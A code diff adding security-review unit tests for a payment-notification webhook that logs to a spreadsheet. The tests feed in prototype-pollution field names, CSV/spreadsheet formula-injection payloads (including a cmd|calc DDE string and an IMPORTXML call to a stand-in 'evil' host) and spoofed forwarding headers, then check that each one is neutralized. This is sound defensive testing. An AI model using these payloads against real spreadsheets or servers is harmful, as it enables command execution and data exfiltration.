@@ -2,8 +2,11 @@ import { beforeEach, describe, expect, it } from "vitest";
 import { resolveConfig } from "@/config/resolve";
 import { clientConfigSchema } from "@/config/schema";
 import { manualProvider } from "@/server/payments/manual";
+import { getPaymentLinkInfoForm, growApiConfig, lookupPaymentLink } from "@/server/payments/grow-api";
 import {
   GROW_LOG_HEADERS,
+  growSourceIp,
+  safeCell,
   growNotifyEnabled,
   growTokenMatches,
   handleGrowNotification,
@@ -266,5 +269,123 @@ describe("v1.5 Grow notify — matching never guesses", () => {
 
   it("email only when no phone matches", () => {
     expect(matchRegistration([{ ...base, phone: "0523334444" }], n, cfg.challenge.cohortId)).toMatchObject({ kind: "linked", basis: "email" });
+  });
+});
+
+describe("v1.5 Grow notify — security review", () => {
+  it("prototype pollution through form field names is impossible", () => {
+    const body = "__proto__[polluted]=1&data[__proto__][polluted]=1&constructor[prototype][polluted]=1&data[transactionId]=5&data[sum]=97";
+    const n = parseGrowNotification(body, "application/x-www-form-urlencoded");
+    expect(({} as Record<string, unknown>).polluted).toBeUndefined();
+    expect(n).toMatchObject({ transactionId: "5" });
+    const many = Array.from({ length: 400 }, (_, i) => `f${i}=1`).join("&");
+    expect(parseGrowNotification(many, "application/x-www-form-urlencoded")).toBeNull();
+  });
+
+  it("source IP: on Vercel only Vercel-set headers count; a client-sent x-forwarded-for is ignored outside dev/test", () => {
+    const h = new Headers({ "x-forwarded-for": "3.123.194.128", "x-vercel-forwarded-for": "6.6.6.6", "x-real-ip": "6.6.6.6" });
+    expect(growSourceIp(h, { VERCEL: "1", APP_ENV: "production" })).toBe("6.6.6.6");
+    expect(growSourceIp(new Headers({ "x-forwarded-for": "3.123.194.128" }), { VERCEL: "1" })).toBe("unknown");
+    expect(growSourceIp(new Headers({ "x-real-ip": "::ffff:3.123.194.128" }), { VERCEL: "1" })).toBe("3.123.194.128");
+    expect(growSourceIp(new Headers({ "x-forwarded-for": "3.123.194.128" }), { APP_ENV: "production" })).toBe("unknown");
+    expect(growSourceIp(new Headers({ "x-forwarded-for": "3.123.194.128" }), { APP_ENV: "preview" })).toBe("unknown");
+    expect(growSourceIp(new Headers({ "x-forwarded-for": "3.123.194.128, 10.0.0.1" }), { APP_ENV: "test" })).toBe("3.123.194.128");
+    expect(growSourceIp(new Headers({ "x-forwarded-for": "<script>" }), { APP_ENV: "test" })).toBe("unknown");
+  });
+
+  it("sheet cells: formulas neutralized, control characters removed, length capped; phone numbers untouched", () => {
+    expect(safeCell('=HYPERLINK("http://x")')).toBe(`'=HYPERLINK("http://x")`);
+    expect(safeCell("@SUM(A1)")).toBe("'@SUM(A1)");
+    expect(safeCell("-2+3+cmd|' /C calc'!A0")).toMatch(/^'/);
+    expect(safeCell("+972501112222")).toBe("+972501112222");
+    expect(safeCell("a\u0000b\nc")).toBe("a b c");
+    expect(safeCell("x".repeat(500))).toHaveLength(200);
+  });
+
+  it("injected payer fields reach the log only as inert text", async () => {
+    await send(growJson({ fullName: '=IMPORTXML("http://evil","//a")', description: "+cmd|calc", payerEmail: "@x" }));
+    const l = logRows()[0]!;
+    expect(col(l, "full_name")).toBe(`'=IMPORTXML("http://evil","//a")`);
+    expect(col(l, "description")).toBe("'+cmd|calc");
+    expect(l.every((c) => !/^[=+@]/.test(c) || /^\+[\d]+$/.test(c))).toBe(true);
+  });
+
+  it("an invalid transactionId is malformed and never written to a registration", async () => {
+    const id = await reg("dana@example.com", "0501112222");
+    expect((await send(growJson({ transactionId: "=1+1" }))).body).toMatchObject({ result: "malformed" });
+    expect((await send(growJson({ transactionId: "x".repeat(65) }))).body).toMatchObject({ result: "malformed" });
+    expect((await row(id)).transaction_id).toBe("");
+    expect(col(logRows()[0]!, "transaction_id")).toBe("");
+  });
+
+  it("verified/paid rows are never modified, even if the row changes between matching and writing", async () => {
+    const id = await reg("dana@example.com", "0501112222");
+    // Business marks the row paid by hand while the notification is being processed.
+    const realList = sheet.listAll.bind(sheet);
+    sheet.listAll = async (t: string) => {
+      const rows = await realList(t);
+      await sheet.updatePayment(tab, id, { payment_status: "paid", transaction_id: "manual-ok", payment_verified_at: NOW.toISOString() });
+      return rows;
+    };
+    const r = await send(growJson());
+    expect(r.body).toMatchObject({ result: "already_linked" });
+    expect(await row(id)).toMatchObject({ payment_status: "paid", transaction_id: "manual-ok", payment_verified_at: NOW.toISOString() });
+  });
+
+  it("linking writes the transaction id only — status and verification time stay as they were", async () => {
+    const id = await reg("dana@example.com", "0501112222");
+    const before = await row(id);
+    await send(growJson());
+    const after = await row(id);
+    expect({ ...after, transaction_id: "" }).toEqual({ ...before, transaction_id: "" });
+    expect(after.payment_status).toBe("pending_manual_verification");
+  });
+});
+
+describe("v1.5 Grow API groundwork — informational only", () => {
+  it("no config without Grow-issued identifiers; never invents values", () => {
+    expect(growApiConfig({})).toBeNull();
+    expect(growApiConfig({ GROW_API_ENV: "sandbox" })).toBeNull();
+    expect(growApiConfig({ GROW_API_ENV: "live", GROW_API_PAGE_CODE: "abc" })).toBeNull();
+    expect(growApiConfig({ GROW_API_ENV: "sandbox", GROW_API_PAGE_CODE: "abc123" })).toEqual({ env: "sandbox", pageCode: "abc123", userId: null, apiKey: null });
+  });
+
+  it("getPaymentLinkInfo request uses the documented host, path and fields", async () => {
+    const api = growApiConfig({ GROW_API_ENV: "sandbox", GROW_API_PAGE_CODE: "pc1" })!;
+    let url = "";
+    let form: FormData | null = null;
+    const f = (async (u: RequestInfo | URL, init?: RequestInit) => {
+      url = String(u);
+      form = init!.body as FormData;
+      return new Response(JSON.stringify({ status: 1, data: { transactions: [{ transactionId: "421100", statusCode: "2", sum: "97" }] } }));
+    }) as typeof fetch;
+    const out = await lookupPaymentLink(api, { transactionId: "421100", paymentLinkProcessId: "12128", paymentLinkProcessToken: "0e515e412128b401f56c791b068b7f77e" }, f);
+    expect(url).toBe("https://sandbox.meshulam.co.il/api/light/server/1.0/getPaymentLinkInfo");
+    expect(Object.fromEntries((form as unknown as FormData).entries())).toEqual({ pageCode: "pc1", paymentLinkProcessId: "12128", paymentLinkProcessToken: "0e515e412128b401f56c791b068b7f77e" });
+    expect(out).toBe("sandbox http 200 status=1; tx found: statusCode=2 sum=97");
+    expect(getPaymentLinkInfoForm({ ...api, apiKey: "k1" }, "1", "t").get("apiKey")).toBe("k1");
+  });
+
+  it("skips without a process token; reports failures without details", async () => {
+    const api = growApiConfig({ GROW_API_ENV: "production", GROW_API_PAGE_CODE: "pc1" })!;
+    expect(await lookupPaymentLink(api, { transactionId: "1", paymentLinkProcessId: "1", paymentLinkProcessToken: "" })).toMatch(/^skipped/);
+    const boom = (async () => {
+      throw new Error("secret detail");
+    }) as typeof fetch;
+    expect(await lookupPaymentLink(api, { transactionId: "1", paymentLinkProcessId: "1", paymentLinkProcessToken: "abcdefgh12" }, boom)).toBe("error: request failed");
+  });
+
+  it("an API answer that says 'paid' still never marks the registration paid", async () => {
+    const id = await reg("dana@example.com", "0501112222");
+    const r = await handleGrowNotification(cfg, sheet, { raw: growJson(), contentType: "application/json", sourceIp: "3.123.194.128", apiCheck: async () => "sandbox http 200 status=1; tx found: statusCode=2 sum=97" }, NOW);
+    expect(r.body).toMatchObject({ result: "linked" });
+    expect(col(logRows()[0]!, "api_check")).toMatch(/tx found/);
+    expect(await row(id)).toMatchObject({ payment_status: "pending_manual_verification", payment_verified_at: "" });
+  });
+
+  it("no API lookup for notifications that already failed the basic checks", async () => {
+    let called = 0;
+    await handleGrowNotification(cfg, sheet, { raw: growJson({ sum: "1" }), contentType: "application/json", sourceIp: "3.123.194.128", apiCheck: async () => (called++, "x") }, NOW);
+    expect(called).toBe(0);
   });
 });
